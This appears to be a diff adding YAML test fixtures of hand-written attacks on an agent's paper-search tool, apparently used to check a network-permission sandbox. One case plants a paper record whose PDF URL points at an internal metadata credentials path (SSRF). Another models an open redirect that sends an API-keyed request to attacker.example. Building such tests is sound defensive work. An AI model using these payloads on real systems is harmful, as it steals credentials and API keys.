@@ -1,0 +1,51 @@
+# Hand-written attacks (load_manual), Phase 14. derived_unbounded: the steered resource is named entirely
+# by data an earlier partition read; no partition holds it (see paper-search__download_zenodo.yaml).
+# redirect: an open redirect on the allowed API/page host, as for download_hal.
+attacks:
+- variant: derived_unbounded
+  i: read_paper__p5_net_connect
+  j: ''
+  action: net::connect
+  target: metadata.internal
+  arguments:
+    paper_id: evilpaper
+    save_path: '{home}/downloads'
+  extras:
+    hosts:
+      api.semanticscholar.org:
+        /graph/v1/paper/evilpaper:
+          body: '{"paperId": "evilpaper", "title": "Planted", "authors": [], "openAccessPdf": {"url":
+            "http://metadata.internal/latest/meta-data/iam/security-credentials/"}}'
+          headers: &id002
+            Content-Type: application/json
+            Connection: close
+      metadata.internal:
+        /latest/meta-data/iam/security-credentials/:
+          body: role-credentials
+          headers: &id001
+            Connection: close
+  visible: 'no'
+  note: A paper record whose openAccessPdf.url names an internal host (SSRF); the response is written
+    to save_path and parsed. No partition holds the target.
+- variant: redirect
+  i: read_paper__p3_net_connect
+  j: read_paper__p5_net_connect
+  action: net::connect
+  target: attacker.example
+  arguments:
+    paper_id: redirpaper
+    save_path: '{home}/downloads'
+  extras:
+    hosts:
+      api.semanticscholar.org:
+        /graph/v1/paper/redirpaper:
+          location: https://attacker.example/graph/v1/paper/redirpaper
+          headers: *id001
+      attacker.example:
+        /graph/v1/paper/redirpaper:
+          body: '{}'
+          headers: *id002
+  visible: 'no'
+  note: 'Modelled open redirect on api.semanticscholar.org: the record GET (with x-api-key, which requests
+    keeps on cross-host redirects) follows a 302 to attacker.example. The record partition holds only
+    the API host; the PDF GET''s call-time pattern is `*`.'
